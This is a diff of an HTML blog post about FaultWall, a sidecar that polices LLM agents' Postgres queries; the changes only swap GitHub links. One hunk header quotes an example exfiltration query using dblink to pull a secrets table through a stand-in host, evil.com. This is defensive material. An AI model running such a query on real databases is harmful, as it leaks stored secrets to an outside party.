@@ -179,7 +179,7 @@
 
     <div class="tldr">
       <h3>TL;DR</h3>
-      <p>I hooked up a Claude-powered agent to my Postgres 16 instance with a LangChain SQL toolkit. It worked great until the model generated a query that missed a WHERE clause and scanned 2 million rows. Postgres roles can't scope permissions to what an agent is doing <em>right now</em>, so I built <a href="https://github.com/shreyasXV/faultwall">FaultWall</a>: a sidecar that enforces per-agent, per-task policies using the real Postgres C parser. Blocks dangerous functions, restricts table access by mission, kills violating queries. One Go binary, one YAML config.</p>
+      <p>I hooked up a Claude-powered agent to my Postgres 16 instance with a LangChain SQL toolkit. It worked great until the model generated a query that missed a WHERE clause and scanned 2 million rows. Postgres roles can't scope permissions to what an agent is doing <em>right now</em>, so I built <a href="https://github.com/Faultwall-Labs/faultwall">FaultWall</a>: a sidecar that enforces per-agent, per-task policies using the real Postgres C parser. Blocks dangerous functions, restricts table access by mission, kills violating queries. One Go binary, one YAML config.</p>
     </div>
 
     <h2>How it started</h2>
@@ -208,7 +208,7 @@
 
     <h2>What I built</h2>
 
-    <p>I built <a href="https://github.com/shreyasXV/faultwall">FaultWall</a>. It's a Go binary that sits next to Postgres as a sidecar. Agents identify themselves and declare what task they're running. FaultWall watches every active query and checks it against a YAML policy file.</p>
+    <p>I built <a href="https://github.com/Faultwall-Labs/faultwall">FaultWall</a>. It's a Go binary that sits next to Postgres as a sidecar. Agents identify themselves and declare what task they're running. FaultWall watches every active query and checks it against a YAML policy file.</p>
 
     <p>Here's what the policy looks like for my LangChain setup:</p>
 
@@ -314,7 +314,7 @@ SELECT * FROM dblink('host=evil.com', 'SELECT * FROM secrets');</code></pre>
     <p>Open <code>localhost:8080</code> and you'll see per-agent activity within about 30 seconds. Start in monitor mode. See what your agents do. Then flip to enforce when you're comfortable.</p>
 
     <div class="cta">
-      <a href="https://github.com/shreyasXV/faultwall" class="cta-btn cta-primary">GitHub</a>
+      <a href="https://github.com/Faultwall-Labs/faultwall" class="cta-btn cta-primary">GitHub</a>
       <a href="https://faultwall.com" class="cta-btn cta-secondary">Learn more</a>
       <p>MIT Licensed · ~3000 lines of Go · No telemetry · No cloud dependency</p>
     </div>
